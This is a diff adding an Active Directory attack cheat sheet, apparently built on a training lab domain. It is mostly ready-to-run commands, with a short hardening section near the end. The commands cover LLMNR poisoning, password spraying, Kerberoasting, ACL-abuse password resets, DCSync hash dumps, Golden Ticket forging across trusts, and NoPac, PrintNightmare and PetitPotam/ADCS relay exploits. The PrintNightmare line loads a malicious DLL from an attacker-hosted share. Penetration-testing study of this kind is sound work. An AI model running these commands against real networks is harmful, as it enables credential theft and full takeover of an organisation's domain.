@@ -1,0 +1,418 @@
+==================================================================
+ACTIVE DIRECTORY ENUMERATION & ATTACKS -- COMPLETE CHEAT SHEET
+Format: command(s) first, then a "#" line explaining what it does.
+Replace IP / USER / PASS / DOMAIN placeholders with real values.
+==================================================================
+
+
+##################################################################
+# 1. EXTERNAL RECON & INITIAL DOMAIN ENUMERATION
+##################################################################
+
+fping -asgq 172.16.5.0/23
+# Fast host discovery sweep across the internal range.
+
+sudo nmap -v -A -iL hosts.txt -oA network_scan
+# Full service/version scan across every discovered host.
+
+nmap --script smb2-security-mode -p445 172.16.5.5
+# Checks whether SMB signing is enforced -- if not, relay attacks become viable.
+
+enum4linux-ng -A 172.16.5.5
+# One-shot null-session enumeration attempt against a likely DC.
+
+# Note: ports 389/636 (LDAP) + 88 (Kerberos) open TOGETHER on one host is the
+# fastest signal you've found a Domain Controller.
+
+
+##################################################################
+# 2. LLMNR/NBT-NS POISONING
+##################################################################
+
+sudo responder -I ens224 -wf
+# Linux -- poisons LLMNR/NBT-NS broadcasts, captures NTLMv2 challenge/response hashes.
+
+Invoke-Inveigh -NBNS Y -ConsoleOutput Y -FileOutput Y
+# Windows (PowerShell) -- same broadcast-poisoning idea, from a Windows host.
+
+hashcat -m 5600 forend_ntlmv2 /usr/share/wordlists/rockyou.txt
+# Cracks a captured NetNTLMv2 hash offline.
+
+
+##################################################################
+# 3. PASSWORD POLICY ENUMERATION
+##################################################################
+
+crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --pass-pol
+# Fastest with valid creds -- dumps the full effective password policy.
+
+rpcclient -U "" -N 172.16.5.5
+# Null session -- then run: querydominfo
+
+enum4linux-ng -P 172.16.5.5
+# Null-session password-policy-focused enumeration.
+
+ldapsearch -x -H ldap://172.16.5.5 -b "DC=inlanefreight,DC=local" | grep -i pwd
+# Pulls pwdHistoryLength/lockoutThreshold attributes directly via LDAP.
+
+net accounts
+# From a domain-joined Windows host -- shows the local effective policy.
+
+
+##################################################################
+# 4. TARGET USER LISTS & PASSWORD SPRAYING
+##################################################################
+
+./kerbrute_linux_amd64 userenum --dc 172.16.5.5 -d inlanefreight.local names.txt
+# Confirms which usernames are REAL via Kerberos pre-auth responses -- zero lockout risk.
+
+ruby username-anarchy -i names.txt
+# Generates likely username patterns (jsmith, j.smith, smithj) from real names.
+
+rpcclient -U "$DOMAIN\$u%$PASSWORD" -c 'getusername' 172.16.5.5
+# Manual spray loop over rpcclient, no extra tooling (wrap in a for-loop over users.txt).
+
+crackmapexec smb 172.16.5.5 -u users.txt -p 'Welcome1' --continue-on-success
+# Sprays one password across a username list over SMB.
+
+./kerbrute_linux_amd64 passwordspray --dc 172.16.5.5 -d inlanefreight.local users.txt 'Welcome1'
+# Kerberos pre-auth based spray -- generally the quietest option.
+
+Import-Module .\DomainPasswordSpray.ps1
+Invoke-DomainPasswordSpray -Password Welcome1 -OutFile sprayed_users.txt -ErrorAction SilentlyContinue
+# Windows-side spraying tool.
+
+
+##################################################################
+# 5. ENUMERATING SECURITY CONTROLS
+##################################################################
+
+Get-AppLockerPolicy -Effective -Xml
+# Reveals application whitelisting rules currently in effect.
+
+$ExecutionContext.SessionState.LanguageMode
+# ConstrainedLanguage mode guts most offensive PowerShell -- check this early.
+
+Get-MpComputerStatus
+# Windows Defender status -- real-time protection, signature age.
+
+Find-LAPSDelegatedGroups
+Get-LAPSComputers
+# LAPSToolkit -- checks for LAPS and who's delegated rights to read passwords.
+
+
+##################################################################
+# 6. CREDENTIALED ENUMERATION -- LINUX
+##################################################################
+
+crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --users
+crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --shares
+# Domain user list / accessible shares.
+
+smbmap -u forend -p Klmcargo2 -d inlanefreight.local -H 172.16.5.5
+# Shares + per-share read/write permissions.
+
+crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 -M spider_plus --share 'Department Shares'
+# Crawls + fingerprints interesting files across a whole share.
+
+python3 windapsearch.py --dc-ip 172.16.5.5 -u forend@inlanefreight.local -p Klmcargo2 --da
+# Direct LDAP enumeration -- here, Domain Admins members.
+
+bloodhound-python -u forend -p Klmcargo2 -ns 172.16.5.5 -d inlanefreight.local -c All
+# Full collection for BloodHound's graph analysis.
+
+
+##################################################################
+# 7. CREDENTIALED ENUMERATION -- WINDOWS
+##################################################################
+
+Get-ADUser -Filter * -Properties * | Select Name,SamAccountName
+Get-ADGroupMember -Identity "Domain Admins"
+Get-ADTrust -Filter *
+# RSAT AD Module basics.
+
+Get-DomainUser -Properties samaccountname,logoncount | Sort-Object logoncount
+# PowerView -- low logon-count accounts are often forgotten service accounts.
+
+Get-DomainGroup -Identity "Domain Admins" | Select-Object member
+# PowerView -- group membership.
+
+
+##################################################################
+# 8. LIVING OFF THE LAND
+##################################################################
+
+echo %USERDOMAIN%
+systeminfo
+wmic qfe get Caption,Description,HotFixID,InstalledOn
+# Confirm domain membership, OS build/patch level -- cross-reference known CVEs.
+
+net user /domain
+net group "Domain Admins" /domain
+# Built-in user/group enumeration, no extra tools.
+
+type $env:APPDATA\..\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+# PowerShell command history -- sometimes contains plaintext passwords.
+
+
+##################################################################
+# 9. KERBEROASTING
+##################################################################
+
+GetUserSPNs.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5 -request
+# Linux (Impacket) -- lists SPN accounts AND requests tickets in one pass.
+
+hashcat -m 13100 kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt
+# Crack offline -- mode 13100 is Kerberos 5 TGS-REP etype 23.
+
+Get-DomainUser -SPN | select samaccountname
+Get-DomainSPNTicket -SPN MSSQLSvc/DEV-PRE-SQL.inlanefreight.local:1433 | fl
+# Windows (PowerView) -- find + request roastable tickets.
+
+Rubeus.exe kerberoast /outfile:hashes.txt
+# Windows (Rubeus) -- grabs every roastable ticket in one command.
+
+Set-DomainObject -Identity adunn -Set @{serviceprincipalname='notahacker/LEGIT'}
+Rubeus.exe kerberoast /user:adunn /outfile:hash.txt
+Set-DomainObject -Identity adunn -Clear serviceprincipalname
+# Targeted Kerberoasting: with GenericWrite on a user, set a FAKE SPN, roast it,
+# then clean up the attribute afterward.
+
+
+##################################################################
+# 10. ACL ABUSE -- PRIMER, ENUMERATION & TACTICS
+##################################################################
+
+Get-DomainObjectAcl -Identity damundsen -ResolveGUIDs | ?{$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteOwner|WriteDACL'}
+# PowerView -- find interesting ACEs on one object.
+
+bloodhound-python -u forend -p Klmcargo2 -ns 172.16.5.5 -d inlanefreight.local -c All
+# BloodHound's whole point: visualize these edges as PATHS, not isolated facts.
+
+# --- Real verified attack chain: wley -> damundsen -> Help Desk Level 1 -> adunn -> DCSync ---
+
+$Cred = New-Object System.Management.Automation.PSCredential('INLANEFREIGHT\wley', (ConvertTo-SecureString 'transporter@4' -AsPlainText -Force))
+# Step 1 -- authenticate as wley (cracked from a captured hash).
+
+$UserPassword = ConvertTo-SecureString 'Pwn3d_by_ACLs!' -AsPlainText -Force
+Set-DomainUserPassword -Identity damundsen -AccountPassword $UserPassword -Credential $Cred
+# Step 2 -- ForceChangePassword: reset damundsen's password, no old password needed.
+
+Add-DomainGroupMember -Identity 'Help Desk Level 1' -Members 'damundsen' -Credential $Cred2
+# Step 3 -- GenericWrite on the group: add damundsen to Help Desk Level 1.
+
+Set-DomainObject -Identity adunn -Set @{serviceprincipalname='nonexistent/BLAHBLAH'} -Credential $Cred3
+# Step 5 -- GenericAll inherited via nested group -- set a fake SPN on adunn, then
+# Kerberoast it (see Section 9) and crack the hash. adunn can run DCSync.
+
+
+##################################################################
+# 11. DCSYNC
+##################################################################
+
+secretsdump.py inlanefreight.local/adunn:Pwn3d_by_ACLs!@172.16.5.5 -just-dc
+# Impacket -- full domain hash dump, offline-crackable afterward.
+
+mimikatz # lsadump::dcsync /user:inlanefreight\krbtgt
+# Mimikatz -- targeted single-account DCSync, e.g. krbtgt for Golden Ticket material.
+
+Get-DomainObjectAcl -Identity "DC=inlanefreight,DC=local" -ResolveGUIDs | ?{$_.ObjectAceType -match 'DS-Replication-Get-Changes'}
+# Audit for unexpected accounts holding replication rights (defensive check too).
+
+
+##################################################################
+# 12. PRIVILEGED ACCESS -- TURNING RIGHTS INTO SHELLS
+##################################################################
+
+evil-winrm -i 172.16.5.5 -u USER -p PASS
+# WinRM -- full PowerShell shell if the target is admin or in Remote Management Users.
+
+impacket-psexec DOMAIN/USER:PASS@172.16.5.5
+# SMB + Service Control Manager -- classic PsExec-style SYSTEM shell.
+
+impacket-wmiexec DOMAIN/USER:PASS@172.16.5.5
+# WMI-based execution -- historically quieter than PsExec (no new service).
+
+xfreerdp /u:USER /p:PASS /v:172.16.5.5
+# Full GUI session.
+
+mssqlclient.py DOMAIN/USER:PASS@172.16.5.5 -windows-auth
+# If the account has SQL access -- chains into Attacking Common Services' MSSQL techniques.
+
+
+##################################################################
+# 13. KERBEROS "DOUBLE HOP" PROBLEM
+##################################################################
+
+Enable-WSManCredSSP -Role Server
+# On the TARGET -- allow CredSSP auth (Workaround 1).
+
+Enable-WSManCredSSP -Role Client -DelegateComputer TARGET
+# On your attack host.
+
+Enter-PSSession -ComputerName TARGET -Credential $Cred -Authentication Credssp
+# Connect using CredSSP -- quick fix, but weakens security (credential becomes reusable).
+
+Register-PSSessionConfiguration -Name doublehopsession -RunAsCredential domain\user
+Restart-Service WinRM
+# Workaround 2, run ON THE PIVOT -- creates a session config that CACHES a usable credential.
+
+Enter-PSSession -ComputerName PIVOT -Credential $Cred -ConfigurationName doublehopsession
+# Reconnect THROUGH the new config -- doesn't carry CredSSP's security trade-off.
+
+
+##################################################################
+# 14. BLEEDING-EDGE VULNERABILITIES
+##################################################################
+
+python3 scanner.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5
+# NoPac -- check if vulnerable.
+
+python3 noPac.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5 -dc-host DC1 --impersonate administrator -use-ldap
+# NoPac -- exploit, ends with a Domain Admin shell (CVE-2021-42278 + CVE-2021-42287).
+
+rpcdump.py @172.16.5.5 | grep -i print
+# PrintNightmare -- confirm the Spooler service is exposed.
+
+python3 CVE-2021-1675.py inlanefreight.local/forend:Klmcargo2@172.16.5.5 '\\10.10.14.3\share\boom.dll'
+# PrintNightmare -- RCE via a malicious print driver DLL (CVE-2021-34527).
+
+certipy find -u forend@inlanefreight.local -p Klmcargo2 -dc-ip 172.16.5.5 -vulnerable
+# PetitPotam/ADCS -- confirm ESC8 (web enrollment + vulnerable template) is present.
+
+python3 ntlmrelayx.py -t http://172.16.5.5/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
+# Start the relay, aimed at the CA's enrollment endpoint.
+
+python3 PetitPotam.py 10.10.14.3 172.16.5.5
+# Coerce the DC's machine account to authenticate to us.
+
+python3 gettgtpkinit.py -cert-pfx dc01.pfx inlanefreight.local/DC01\$ dc01.ccache
+# Use the stolen cert (PKINIT) to request a real TGT, as the DC.
+
+export KRB5CCNAME=dc01.ccache
+secretsdump.py -k -no-pass inlanefreight.local/DC01\$@dc01.inlanefreight.local -just-dc
+# Full DCSync -- as the Domain Controller itself. Zero credentials needed at the start.
+
+
+##################################################################
+# 15. MISCELLANEOUS MISCONFIGURATIONS
+##################################################################
+
+findstr /S /I cpassword \\inlanefreight.local\SYSVOL\inlanefreight.local\Policies\*.xml
+# Hunt SYSVOL for GPP-stored credentials (MS14-025 -- decryption key is public).
+
+Get-DomainComputer -Unconstrained
+# PowerView -- find computers configured for unconstrained delegation (credential trap).
+
+Get-ADUser -Filter {PasswordNeverExpires -eq $true -or PasswordNotRequired -eq $true} -Properties PasswordNeverExpires,PasswordNotRequired
+# Find accounts with weak password requirements.
+
+# Also check manually: password in the "description" field of user objects --
+# trivial to grep for once enumerated (Get-ADUser -Properties Description).
+
+
+##################################################################
+# 16. DOMAIN TRUSTS -- PRIMER & ENUMERATION
+##################################################################
+
+Get-ADTrust -Filter *
+# RSAT AD Module.
+
+Get-DomainTrust
+# PowerView -- direct trusts of this domain.
+
+Get-DomainTrustMapping
+# PowerView -- maps the WHOLE trust landscape, not just direct trusts.
+# Look for: TrustDirection=Bidirectional + TrustAttributes=FOREST_TRANSITIVE
+# (highest-value finding -- compromise of either forest reaches the other).
+
+
+##################################################################
+# 17. ATTACKING DOMAIN TRUSTS -- CHILD -> PARENT
+##################################################################
+
+mimikatz # lsadump::dcsync /user:LOGISTICS\krbtgt
+# Step 1 -- DCSync the CHILD domain's own krbtgt (requires DA in the child already).
+
+Get-DomainSID
+# Grab the PARENT domain's SID first (needed for the next step).
+
+mimikatz # kerberos::golden /user:Administrator /domain:LOGISTICS.inlanefreight.local /sid:<child-domain-SID> /krbtgt:<child-krbtgt-hash> /sids:<parent-Enterprise-Admins-SID> /ptt
+# Step 3 -- forge a Golden Ticket carrying the PARENT's Enterprise Admins SID in
+# SID History. SID Filtering does NOT apply within a single forest.
+
+dir \\inlanefreight.local\C$
+# Step 4 -- present the ticket; the parent domain honors the injected SID history.
+
+
+##################################################################
+# 18. ATTACKING DOMAIN TRUSTS -- CROSS-FOREST
+##################################################################
+
+Get-DomainForeignGroupMember -Domain FREIGHTLOGISTICS.LOCAL
+# Find accounts from OUR domain sitting inside THEIR groups.
+
+Get-DomainForeignUser -Domain FREIGHTLOGISTICS.LOCAL
+# The reverse -- their accounts with rights in ours.
+
+GetUserSPNs.py FREIGHTLOGISTICS.LOCAL/ourdomainuser@dc.freightlogistics.local -request
+# Kerberoasting still works ACROSS a forest trust, in whichever direction auth is permitted.
+# Note: SID Filtering DOES apply here (unlike child->parent), so the Golden
+# Ticket/SID History trick from Section 17 is blocked across forests.
+
+
+##################################################################
+# 19. HARDENING & ADDITIONAL AUDITING
+##################################################################
+
+ADRecon.ps1
+# Generates a comprehensive Excel report of the domain's current state --
+# useful for both attacker recon AND defender baseline audits.
+
+# Key hardening controls to recommend in a report:
+#   - Tiered administration model (Tier 0/1/2 separation)
+#   - LAPS everywhere (randomized, rotated local admin passwords)
+#   - Disable NTLM where possible, enforce SMB signing
+#   - MachineAccountQuota = 0
+#   - Regular BloodHound audits of your OWN domain
+#   - SID Filtering enforced on all external/forest trusts
+
+
+##################################################################
+# QUICK PICKER -- "I have X, I need Y"
+##################################################################
+
+No creds at all, on the internal network
+  -> LLMNR/NBT-NS poisoning (Responder) for a first hash, entirely passive
+
+Have a password policy but no valid creds yet
+  -> kerbrute userenum (build list) then kerbrute passwordspray (one attempt per window)
+
+One valid domain credential, any privilege level
+  -> bloodhound-python -c All -- map the WHOLE domain's attack paths immediately
+
+Found an SPN account in BloodHound/PowerView
+  -> Kerberoasting (Section 9) -- crack offline, zero further DC contact needed
+
+Found GenericAll/GenericWrite/ForceChangePassword on an object
+  -> ACL abuse chain (Section 10) -- walk it exactly like the wley->adunn example
+
+Have an account with Replication rights (DCSync)
+  -> secretsdump.py -just-dc -- full domain compromise
+
+Already Domain Admin in a CHILD domain
+  -> ExtraSids/Golden Ticket (Section 17) -- escalate to the parent/forest
+
+Compromised domain has a forest trust to another company
+  -> Get-DomainForeignGroupMember (Section 18) -- check for nested foreign admins
+
+WinRM session can't reach a second host as you
+  -> Kerberos Double Hop fix (Section 13) -- Register-PSSessionConfiguration
+
+Patched-looking domain, nothing obvious works
+  -> Check Bleeding-Edge Vulnerabilities (Section 14) -- NoPac, PrintNightmare,
+     PetitPotam+ADCS ESC8 are still commonly unpatched in the wild
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
